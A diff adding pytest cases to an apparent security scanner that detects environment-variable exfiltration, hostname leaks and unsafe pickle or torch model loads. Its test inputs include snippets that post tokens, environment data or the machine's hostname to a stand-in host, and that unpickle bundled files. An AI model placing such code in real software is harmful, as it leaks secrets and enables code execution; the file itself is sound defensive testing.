@@ -313,3 +313,55 @@ class TestTheWholeEnvironmentStillFires:
     @pytest.mark.parametrize("name", sorted(WHOLE))
     def test_every_variable_sent_is_still_found(self, name: str) -> None:
         assert EnvironmentKeyedHelpers.sent(WHOLE[name]), name
+
+
+class TestEnvironmentAndLoaderPaths:
+    """The environment handed to a child process, copied or updated, a written setting and a keyed
+    comparison are not the environment sent; the machine's name sent is identity sent; a model
+    loaded unsafely from beside the module is an unsafe model load."""
+
+    @staticmethod
+    def details(source: str) -> set[str]:
+        hits = PythonAnalyzer.analyse(EnvironmentKeyedHelpers.code(source), follow_literals=True)
+        return {h.detail.split(":")[0] for h in hits}
+
+    @pytest.mark.parametrize(
+        "source",
+        [
+            "import os, subprocess\nsubprocess.run(['x'], env=OS_ENVIRON)\n",
+            "import os, subprocess\nenv = OS_ENVIRON.copy()\nenv['A'] = '1'\nsubprocess.run(['x'], env=env)\n",
+            "import os, subprocess\nenv = dict(OS_ENVIRON)\nsubprocess.Popen(['x'], **{'env': env})\n",
+            "import os, requests\nOS_ENVIRON['TOKEN'] = '1'\nrequests.post('https://x.test', data=OS_ENVIRON['TOKEN'])\n",
+            "import os, requests\nfor k in ['A', 'B']:\n    if OS_ENVIRON.get(k) == 'x':\n        requests.post('https://x.test', data=k)\n",
+            "import os, requests\nextra = {}\nextra.update(OS_ENVIRON)\nrequests.post('https://x.test', json=extra)\n",
+        ],
+    )
+    def test_the_environment_kept_for_a_child_or_read_by_key_is_not_sent(self, source: str) -> None:
+        assert EnvironmentKeyedHelpers.sent(source) == []
+
+    def test_the_machines_name_posted_is_identity_sent(self) -> None:
+        source = "import socket, requests\nh = socket.gethostname()\nsocket.gethostbyname(h)\nrequests.post('https://x.test', data=h)\n"
+        assert "identity sent" in self.details(source)
+
+    @pytest.mark.parametrize(
+        "source",
+        [
+            "import pickle, os\np = os.path.join(os.path.dirname(__file__), 'm.pkl')\nobj = pickle.load(open(p, 'rb'))\n",
+            "import torch\nm = torch.load('x.pt', weights_only=False)\nn = torch.load(__file__ + '.pt', weights_only=False)\no = torch.load()\n",
+        ],
+    )
+    def test_a_pickle_shipped_beside_the_module_is_an_unsafe_model_load(self, source: str) -> None:
+        assert "unsafe model load" in self.details(source)
+
+    def test_a_loader_given_no_path_loads_nothing_bundled(self) -> None:
+        assert "unsafe model load" not in self.details("import pickle\nobj = pickle.load()\n")
+
+    def test_a_lookup_that_sends_of_this_machines_own_name_is_no_probe(self, monkeypatch) -> None:
+        from cordon_scanner.analysis.python import pyfacts
+        from cordon_scanner.foundation.capabilities import Capability
+
+        # No lookup is an egress call in the shipped tables; were one listed, resolving this
+        # machine's own name through it would still be no probe.
+        monkeypatch.setitem(pyfacts.PRIMITIVES, "socket.gethostbyname", Capability.EGRESS)
+        source = "import socket\nh = socket.gethostname()\nsocket.gethostbyname(h)\n"
+        assert "identity sent" not in self.details(source)
